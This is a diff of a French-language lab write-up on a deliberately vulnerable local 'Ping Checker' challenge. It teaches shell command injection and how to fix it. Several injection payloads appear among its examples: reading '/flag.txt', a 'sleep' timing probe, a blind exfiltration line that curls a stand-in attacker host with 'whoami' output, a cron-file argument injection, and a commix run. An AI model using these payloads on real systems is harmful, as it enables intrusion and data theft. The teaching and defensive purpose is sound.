@@ -2,9 +2,20 @@
 
 Challenge cible : **http://localhost:5003/** (Ping Checker). Le champ `host` est passé à `ping -c 1 <host>` dans un shell système.
 
-## Comment ça marche
+## Résumé
 
-L'appli fait (en gros) :
+Quand une application construit une commande système en y collant du texte venu de l'utilisateur, les caractères spéciaux du shell (`;`, `&&`, `|`, backticks...) ne sont plus de simples caractères : ils redeviennent de la syntaxe shell. Le serveur croit lancer `ping`, il lance en réalité `ping` PUIS n'importe quelle autre commande que tu as ajoutée, avec les droits du processus serveur.
+
+## Sous-types
+
+### Classique (in-band)
+La sortie de la commande injectée est directement renvoyée dans la réponse HTTP — c'est le cas de ce challenge : on voit le résultat de `cat /flag.txt` affiché sur la page.
+
+### Blind
+La sortie n'apparaît jamais dans la réponse. On confirme et on exploite via un canal indirect : un délai mesurable (`sleep 5`), ou une requête sortante vers un serveur que l'attaquant contrôle (`curl http://attaquant/$(whoami)`), dont les logs révèlent le résultat.
+
+### Injection d'arguments (argument injection)
+Variante plus subtile : l'appli ne passe pas par un shell (`shell=False`), mais construit quand même la LISTE d'arguments d'un binaire à partir d'une entrée non validée. Si l'entrée commence par `-`, elle peut être interprétée comme une option du programme plutôt qu'une valeur (ex: injecter `--output=/etc/cron.d/x` dans un outil qui écrit un fichier), sans jamais casser de syntaxe shell.
 
 ```python
 subprocess.check_output("ping -c 1 " + host, shell=True)
@@ -79,8 +90,15 @@ time curl -s http://localhost:5003/ -X POST --data-urlencode "host=127.0.0.1; sl
 commix --url="http://localhost:5003/" --data="host=127.0.0.1"
 ```
 
-## À retenir pour se défendre
+## Défense
 
-- Ne jamais passer d'entrée utilisateur à un shell. Utiliser `subprocess.run(["ping","-c","1",host], shell=False)` avec une liste d'arguments.
-- Valider l'entrée avec une liste blanche stricte (ex: regex IP/hostname uniquement).
-- Si un shell est inévitable, échapper avec `shlex.quote()`.
+- Ne jamais passer d'entrée utilisateur à un shell — la correction du challenge serait :
+
+```python
+# vulnérable : subprocess.check_output("ping -c 1 " + host, shell=True)
+subprocess.run(["ping", "-c", "1", host], shell=False, timeout=5)
+```
+
+- Une liste d'arguments (`shell=False`) empêche tout caractère spécial shell d'être réinterprété — `host` reste une simple chaîne, jamais de la syntaxe.
+- Valider l'entrée avec une liste blanche stricte en plus (ex: regex IP/hostname uniquement) — défense en profondeur, pas un remplacement.
+- Si un shell est vraiment inévitable, échapper avec `shlex.quote()` — mais c'est le dernier recours, pas la première ligne de défense.
